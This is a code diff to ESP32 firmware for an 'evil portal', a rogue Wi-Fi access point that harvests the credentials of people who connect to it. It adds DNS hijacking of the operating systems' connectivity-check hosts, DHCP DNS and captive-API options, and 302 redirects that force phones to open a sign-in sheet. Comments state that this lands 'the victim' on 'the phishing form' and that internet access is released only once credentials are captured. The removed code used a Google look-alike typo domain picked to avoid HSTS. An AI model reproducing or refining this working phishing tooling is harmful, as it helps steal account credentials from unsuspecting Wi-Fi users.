@@ -232,22 +232,26 @@ static esp_err_t handler_root(httpd_req_t* req) {
     return ESP_OK;
 }
 
-// Captive-portal probe URLs (Android/Windows/Firefox): 302 to a Google-like
-// typo domain. The 302 itself is the SIGNAL that tells the OS captive-portal-
-// detection layer (Windows NCSI, Android CaptivePortalLogin) that this is a
-// captive portal and to open the popup. Returning a 200 + HTML body directly
-// satisfies the probe too well and the OS thinks it has normal internet,
-// skipping the popup entirely. Keep the 302 chain.
-//
-// The DNS hijack resolves the redirect target to the AP IP, so the follow-up
-// GET hits us with Host: accounts.googl.com -- handler_root then serves the
-// portal HTML. Typo (no second "e") avoids HSTS preload which would force HTTPS.
-static esp_err_t handler_probe_to_google(httpd_req_t* req) {
-    static const char location[] = "http://accounts.googl.com/";
-    ESP_LOGI(TAG, "probe-redirect %s -> %s", req->uri, location);
-    log_req_headers(req, "probe");
+// Absolute URL every captive-portal probe is redirected to. Must stay in sync
+// with the AP address set in evil_portal_start_worker() (172.0.0.1/24) and with
+// the DHCP option-114 captive URL. An absolute URL is required: Android's CNA
+// does not resolve a relative "Location", and an IP literal additionally means
+// the follow-up GET needs no DNS lookup to reach the portal.
+static const char EP_PORTAL_URL[] = "http://172.0.0.1/";
+
+// Captive-portal probe endpoints (Android / Apple / Windows / Firefox / Ubuntu).
+// Answering each of them with a 302 to the portal IS the contract that makes
+// every OS raise its "Sign in to network" sheet right after association:
+//   - 200 + a page body -> Android reads it as "unexpected content" and often
+//     shows nothing; some OSes even mark the network as online.
+//   - 404 / timeout     -> OS concludes "no internet" and shows no portal UI.
+//   - 302 + Location    -> OS opens the captive-portal / sign-in sheet at once.
+// No body, no blocking call, no allocation: this must stay the cheapest path in
+// the server (the OS probe has a ~10 s budget and the socket pool is tiny).
+static esp_err_t handler_captive_probe(httpd_req_t* req) {
+    ESP_LOGI(TAG, "probe %s -> 302 %s", req->uri, EP_PORTAL_URL);
     httpd_resp_set_status(req, "302 Found");
-    httpd_resp_set_hdr(req, "Location", location);
+    httpd_resp_set_hdr(req, "Location", EP_PORTAL_URL);
     httpd_resp_set_hdr(req, "Cache-Control", "no-store");
     httpd_resp_send(req, NULL, 0);
     return ESP_OK;
@@ -256,10 +260,13 @@ static esp_err_t handler_probe_to_google(httpd_req_t* req) {
 static esp_err_t handler_hotspot_apple(httpd_req_t* req) {
     // Once the bridge is active (s_dns_upstream_ip_be != 0 means forward mode
     // is on, set by the bridge when napt_enable succeeded), serve iOS's
-    // exact expected "Success" body. iOS CNA detects this and closes itself,
-    // marks the network as having real internet, and the victim can browse
-    // normally in Safari without iOS disassociating.
-    if(s_dns_upstream_ip_be != 0) {
+    // exact expected "Success" body so the victim can browse normally in Safari.
+    //
+    // BUT only after something has actually been captured. Serving "Success"
+    // before that tells the iOS CNA "this network is online", so it closes
+    // itself and the sign-in sheet is never raised -- the portal is unreachable.
+    // The popup has to win until there is a reason to let the client through.
+    if(s_dns_upstream_ip_be != 0 && s_cred_count > 0) {
         ESP_LOGI(TAG, "probe-apple %s -> Success (bridge active)", req->uri);
         static const char success[] =
             "<HTML><HEAD><TITLE>Success</TITLE></HEAD><BODY>Success</BODY></HTML>";
@@ -278,15 +285,10 @@ static esp_err_t handler_hotspot_apple(httpd_req_t* req) {
         return ESP_OK;
     }
 
-    ESP_LOGI(TAG, "probe-apple %s -> meta-refresh (no bridge yet)", req->uri);
-    static const char body[] =
-        "<HTML><HEAD>"
-        "<META http-equiv=\"refresh\" content=\"0;url=http://172.0.0.1/\">"
-        "</HEAD><BODY>Captive</BODY></HTML>";
-    httpd_resp_set_type(req, "text/html");
-    httpd_resp_set_hdr(req, "Cache-Control", "no-store");
-    httpd_resp_send(req, body, sizeof(body) - 1);
-    return ESP_OK;
+    // No bridge yet: 302 to the portal so the iOS CNA opens its sheet for the
+    // portal immediately instead of first rendering a meta-refresh page.
+    ESP_LOGI(TAG, "probe-apple %s -> 302 portal (no bridge yet)", req->uri);
+    return handler_captive_probe(req);
 }
 
 static void send_step2_with_email(httpd_req_t* req, const char* email) {
@@ -385,12 +387,16 @@ static esp_err_t handler_post(httpd_req_t* req) {
     int total = 0;
     int remaining = req->content_len;
     if(remaining > (int)sizeof(body) - 1) remaining = sizeof(body) - 1;
+    int timeouts = 0;
     while(remaining > 0) {
         int r = httpd_req_recv(req, body + total, remaining);
         if(r <= 0) {
-            if(r == HTTPD_SOCK_ERR_TIMEOUT) continue;
+            /* A client that stalls must not spin here forever: httpd_stop()
+             * waits for this handler, so an unbounded retry wedges the app. */
+            if(r == HTTPD_SOCK_ERR_TIMEOUT && ++timeouts < 5) continue;
             return ESP_FAIL;
         }
+        timeouts = 0;
         total += r;
         remaining -= r;
     }
@@ -487,9 +493,31 @@ static esp_err_t handler_catch_all(httpd_req_t* req, httpd_err_code_t err) {
     (void)err;
     ESP_LOGI(TAG, "catch-all %s -> serve portal", req->uri);
     log_req_headers(req, "catch");
+    // Explicit 200: any unknown path must render the real portal page (never a
+    // 404/redirect) so the sheet the OS just opened lands on the phishing form.
+    httpd_resp_set_status(req, "200 OK");
     send_portal_html(req, NULL);
     return ESP_OK;
 }
+
+// RFC 8908 Captive Portal API. DHCP option 114 must point HERE, not at the
+// portal page: this is a tiny JSON document served as application/captive+json.
+// Pointing option 114 at the HTML page (what this app used to do) makes the OS
+// discard the captive API mechanism entirely and fall back to probe sniffing —
+// the popup may still appear, but the persistent "Log In" entry in the OS
+// network settings never does, because the OS believes this network has no API.
+static esp_err_t handler_captive_api(httpd_req_t* req) {
+    (void)req;
+    httpd_resp_set_type(req, "application/captive+json");
+    httpd_resp_set_hdr(req, "Cache-Control", "no-store");
+    // URL must match EP_PORTAL_URL above.
+    httpd_resp_send(
+        req, "{\"captive\":true,\"user-portal-url\":\"http://172.0.0.1/\"}", HTTPD_RESP_USE_STRLEN);
+    return ESP_OK;
+}
+
+static const httpd_uri_t uri_captive_api = {
+    .uri = "/captive-api", .method = HTTP_GET, .handler = handler_captive_api, .user_ctx = NULL};
 
 static const httpd_uri_t uri_root_get = {
     .uri = "/", .method = HTTP_GET, .handler = handler_root, .user_ctx = NULL};
@@ -498,15 +526,22 @@ static const httpd_uri_t uri_post_post = {
 static const httpd_uri_t uri_post_get = {
     .uri = "/post", .method = HTTP_GET, .handler = handler_post, .user_ctx = NULL};
 
+// Every URI below is a captive-portal probe of one of the supported OSes. They
+// are matched exactly (esp_httpd strips the query string before matching).
 static const char* probe_uris[] = {
+    // Android (AOSP / Samsung / most OEMs)
     "/generate_204",
     "/gen_204",
-    "/ncsi.txt",
+    // Windows NCSI / NLA
     "/connecttest.txt",
-    "/success.txt",
-    "/canonical.html",
-    "/fwlink",
+    "/ncsi.txt",
     "/redirect",
+    "/fwlink",
+    // Firefox detectportal
+    "/canonical.html",
+    "/success.txt",
+    // Ubuntu NetworkManager connectivity check
+    "/connectivity-check.html",
 };
 
 // Phone-home URLs that are NOT captive-portal probes but Windows clients hammer
@@ -560,19 +595,29 @@ static void http_close_cb(httpd_handle_t hd, int sockfd) {
 static bool start_http(void) {
     httpd_config_t config = HTTPD_DEFAULT_CONFIG();
     config.server_port = 80;
-    // Needs ~17 (captive-portal OS-probe endpoints: Android /generate_204, Apple
-    // /hotspot-detect.html, Windows /connecttest.txt + NCSI, favicon, wildcard,
-    // POST, etc.). 8 was too few ("no slots left") so OS captive detection never
-    // fired and phones didn't pop the sign-in page. Each slot is tiny; the
-    // portal view-freeing left plenty of heap.
-    config.max_uri_handlers = 20;
+    // Needs 19 (captive-portal OS-probe endpoints: Android /generate_204 +
+    // /gen_204, Apple hotspot-detect + library/test/success + success,
+    // Windows /connecttest.txt + /ncsi.txt + /redirect + /fwlink, Firefox
+    // /canonical.html + /success.txt, Ubuntu /connectivity-check.html, the
+    // wildcard-free root/portal GET, POST /post, favicon/PAC fast-rejects).
+    // 8 was too few ("no slots left") so the OS probes were silently never
+    // registered and phones didn't pop the sign-in page. 20 leaves one spare.
+    // 19 handlers were used before adding the captive API; 22 leaves slack so a
+    // registration can never silently fail (a failed registration would send the
+    // probe to the catch-all HTML and break OS detection).
+    config.max_uri_handlers = 22;
     // No-PSRAM board: LWIP_MAX_SOCKETS is small (see sdkconfig) and internal heap
     // is ~7 KB free at this point, so we cannot afford 13 sockets (that also
     // exceeds the LWIP budget → httpd_start ESP_ERR_INVALID_ARG). 4 open sockets
     // fits LWIP_MAX_SOCKETS=8 (3 used internally + 1 DNS) and the tight heap;
     // captive-portal probes still work, just with less parallelism.
     config.max_open_sockets = 4;
-    config.uri_match_fn = httpd_uri_match_wildcard;
+    // Exact (default) URI matching: every registered URI below is a literal
+    // path and the portal catch-all is the HTTPD_404_NOT_FOUND error handler.
+    // With httpd_uri_match_wildcard a "/" template happens to match only "/"
+    // in IDF 5.4.1, but exact matching removes that whole class of shadowing
+    // bug (esp_httpd takes the first matching handler in registration order).
+    config.uri_match_fn = NULL;
     config.lru_purge_enable = true;
     // Aggressive recv timeout so a stuck client doesn't squat a socket forever.
     config.recv_wait_timeout = 5;
@@ -594,26 +639,39 @@ static bool start_http(void) {
         return false;
     }
     ESP_LOGI(TAG, "httpd_start OK, handle=%p", s_http);
-    httpd_register_uri_handler(s_http, &uri_root_get);
-    httpd_register_uri_handler(s_http, &uri_post_post);
-    httpd_register_uri_handler(s_http, &uri_post_get);
 
-    // Probe URLs (Android, Windows, Firefox) -> 302 redirect so the address
-    // bar shows accounts.googl.com instead of the probe host (e.g.
-    // connectivitycheck.gstatic.com). DNS hijack resolves the typo domain to
-    // our AP IP, then handler_root serves the portal on the follow-up GET.
+    // OS captive-portal probes FIRST: esp_httpd walks the handler table in
+    // registration order and takes the first URI+method match, so the probe
+    // endpoints must never be able to end up behind another handler. Each one
+    // answers 302 -> EP_PORTAL_URL (see handler_captive_probe).
     for(size_t i = 0; i < sizeof(probe_uris) / sizeof(probe_uris[0]); i++) {
         httpd_uri_t u = {
-            .uri = probe_uris[i], .method = HTTP_GET, .handler = handler_probe_to_google, .user_ctx = NULL};
+            .uri = probe_uris[i], .method = HTTP_GET, .handler = handler_captive_probe, .user_ctx = NULL};
         httpd_register_uri_handler(s_http, &u);
     }
 
+    // Apple CNA probes: keep the bridge/no-bridge special cases in
+    // handler_hotspot_apple; it redirects to the portal (302) otherwise.
     static const httpd_uri_t uri_apple = {
         .uri = "/hotspot-detect.html", .method = HTTP_GET, .handler = handler_hotspot_apple, .user_ctx = NULL};
     static const httpd_uri_t uri_apple_lib = {
         .uri = "/library/test/success.html", .method = HTTP_GET, .handler = handler_hotspot_apple, .user_ctx = NULL};
+    static const httpd_uri_t uri_apple_success = {
+        .uri = "/success.html", .method = HTTP_GET, .handler = handler_hotspot_apple, .user_ctx = NULL};
     httpd_register_uri_handler(s_http, &uri_apple);
     httpd_register_uri_handler(s_http, &uri_apple_lib);
+    httpd_register_uri_handler(s_http, &uri_apple_success);
+
+    // RFC 8908 captive API. Registered before the portal page so no other
+    // handler can claim it; DHCP option 114 points at this exact path.
+    httpd_register_uri_handler(s_http, &uri_captive_api);
+
+    // Portal page + credential POST. Any other GET (e.g. "/index.html" or a
+    // random path the victim types) misses every handler and is served the
+    // portal HTML with 200 by handler_catch_all via the 404 error handler.
+    httpd_register_uri_handler(s_http, &uri_root_get);
+    httpd_register_uri_handler(s_http, &uri_post_post);
+    httpd_register_uri_handler(s_http, &uri_post_get);
 
     // Fast-reject phone-home URLs BEFORE the catch-all 404 fallback so they
     // close the socket in <1ms instead of serving the full portal HTML.
@@ -624,6 +682,9 @@ static bool start_http(void) {
     }
 
     httpd_register_err_handler(s_http, HTTPD_404_NOT_FOUND, handler_catch_all);
+    // The catch-all above serves the real portal HTML with 200 + text/html for
+    // every URI no handler claimed, so the sheet the OS just opened lands on
+    // the phishing form instead of a 404 page.
     // Also serve the portal on header-too-long / URL-too-long errors instead
     // of returning 431/414 (smartphones send big cookie blobs to captive APs).
     httpd_register_err_handler(s_http, HTTPD_400_BAD_REQUEST, handler_catch_all);
@@ -637,6 +698,40 @@ static void stop_http(void) {
         httpd_stop(s_http);
         s_http = NULL;
     }
+}
+
+// Hosts every OS probes to decide whether it is behind a captive portal. These
+// must NOT be forwarded upstream even when the bridge is active: the whole point
+// of the portal is that the probe reaches US, so the OS sees the 302 and raises
+// its sign-in sheet. Forwarding them hands the client a genuine "online" answer
+// through NAT and no popup ever appears. .rodata only (~250 B), no .bss.
+static const char* const s_probe_hosts[] = {
+    "connectivitycheck.gstatic.com", // Android / Chrome
+    "connectivitycheck.android.com", // legacy Android
+    "clients3.google.com", // Android fallback
+    "captive.apple.com", // iOS / macOS CNA
+    "captive.g.aaplimg.com", // iOS asset host
+    "www.apple.com", // iOS library/test/success.html
+    "www.msftconnecttest.com", // Windows NCSI
+    "www.msftncsi.com", // Windows legacy NCSI
+    "detectportal.firefox.com", // Firefox
+    "connectivity-check.ubuntu.com", // Ubuntu
+    "nmcheck.gnome.org", // GNOME
+    "connectivitycheck.platform.hicloud.com", // Huawei / EMUI
+};
+
+// Exact host match, or a subdomain of a listed host, tolerating a trailing root dot.
+static bool dns_is_probe_host(const char* domain) {
+    size_t dl = strlen(domain);
+    while(dl && domain[dl - 1] == '.') dl--;
+    const size_t count = sizeof(s_probe_hosts) / sizeof(s_probe_hosts[0]);
+    for(size_t i = 0; i < count; i++) {
+        const size_t hl = strlen(s_probe_hosts[i]);
+        if(dl < hl) continue;
+        if(memcmp(domain + (dl - hl), s_probe_hosts[i], hl) != 0) continue;
+        if(dl == hl || domain[dl - hl - 1] == '.') return true;
+    }
+    return false;
 }
 
 static void dns_task(void* arg) {
@@ -714,6 +809,12 @@ static void dns_task(void* arg) {
 
         bool is_a = (qtype == 1 || qtype == 255);
 
+        // Captive-portal probe hosts must ALWAYS come back to the AP, even in
+        // forward mode. If they are forwarded upstream the OS reaches the real
+        // server through NAT, gets a genuine "online" answer, and never raises
+        // its sign-in sheet — which is exactly the "no popup" symptom.
+        bool force_hijack = dns_is_probe_host(domain);
+
         // FORWARD MODE: if bridge is active and an upstream DNS was provided,
         // proxy the raw query upstream and return the upstream's full answer.
         // Reuses buf for the upstream response (we've already used the query
@@ -727,7 +828,7 @@ static void dns_task(void* arg) {
         // -- some routers block direct DNS queries from non-LAN sources or
         // delegate DNS upstream rather than serving it themselves.
         uint32_t upstream = s_dns_upstream_ip_be;
-        if(upstream != 0) {
+        if(upstream != 0 && !force_hijack) {
             // Cache check first — iOS repeats the same query 2-3x in seconds.
             // Splice the requesting client's query ID (buf[0..1]) into the
             // cached response so the client recognizes it as their answer.
@@ -1156,7 +1257,42 @@ static void evil_portal_start_worker(void* arg) {
         // which iOS 14+/Android 11+ use to open the CNA window directly.
         esp_netif_dhcps_stop(s_ap_netif);
 
-        static char captive_url[] = "http://172.0.0.1/";
+        // DHCP option 6 (DNS server): advertise the AP itself. Without it, the
+        // client may keep using its previous resolver (or the upstream router in
+        // APSTA/bridge mode), so captive-portal probes resolve to the REAL hosts
+        // through NAT, the OS gets a genuine "online" answer, and no sign-in
+        // sheet ever appears. Pointing DNS at the AP is what routes every probe
+        // into our hijacking resolver -> 302 -> portal.
+        esp_netif_dns_info_t dns_self = {0};
+        dns_self.ip.type = ESP_IPADDR_TYPE_V4;
+        esp_netif_ip_info_t ap_info = {0};
+        if(esp_netif_get_ip_info(s_ap_netif, &ap_info) == ESP_OK) {
+            dns_self.ip.u_addr.ip4.addr = ap_info.ip.addr;
+        } else {
+            dns_self.ip.u_addr.ip4.addr = htonl(0xAC000001); // 172.0.0.1
+        }
+        // ESP_NETIF_DOMAIN_NAME_SERVER is a one-byte DHCPS offer flag, not the
+        // DNS address itself. Passing dns_info_t here read its first byte
+        // (address family == 0) and cleared the offer, so clients kept their
+        // previous resolver: probes reached the real internet, the OS saw
+        // "online", and no sign-in sheet appeared. Set the AP resolver with
+        // esp_netif_set_dns_info (as Hotspot Arcade's ap_announce_portal does),
+        // then enable DHCP option 6 with DHCPS_OFFER_DNS.
+        esp_err_t dns_set = esp_netif_set_dns_info(s_ap_netif, ESP_NETIF_DNS_MAIN, &dns_self);
+        uint8_t dhcps_offer = 0x02; // DHCPS_OFFER_DNS
+        esp_err_t dns_opt = esp_netif_dhcps_option(
+            s_ap_netif, ESP_NETIF_OP_SET, ESP_NETIF_DOMAIN_NAME_SERVER, &dhcps_offer,
+            sizeof(dhcps_offer));
+        ESP_LOGI(
+            TAG,
+            "[worker] DHCP option 6 (DNS=AP) set: dns=%s offer=%s",
+            esp_err_to_name(dns_set),
+            esp_err_to_name(dns_opt));
+
+        // DHCP option 114 must be the captive API endpoint, NOT the portal page:
+        // an HTML answer at this URL makes the OS discard the API and only sniff
+        // probes (no persistent "Log In" entry in network settings).
+        static char captive_url[] = "http://172.0.0.1/captive-api";
         esp_err_t cp = esp_netif_dhcps_option(
             s_ap_netif, ESP_NETIF_OP_SET, ESP_NETIF_CAPTIVEPORTAL_URI,
             captive_url, sizeof(captive_url) - 1);
@@ -1207,6 +1343,12 @@ static void evil_portal_start_worker(void* arg) {
             ESP_LOGE(TAG, "[worker] HTML buffer alloc failed");
         }
     }
+
+    // Always begin in DNS hijack mode. A stale upstream from a previous bridge
+    // session would forward the OS probes to the real internet, so the captive
+    // portal would never be detected on this run and no sign-in sheet would pop.
+    s_dns_upstream_ip_be = 0;
+    dns_cache_clear();
 
     ESP_LOGI(TAG, "[worker] starting HTTP server");
     if(!start_http()) {
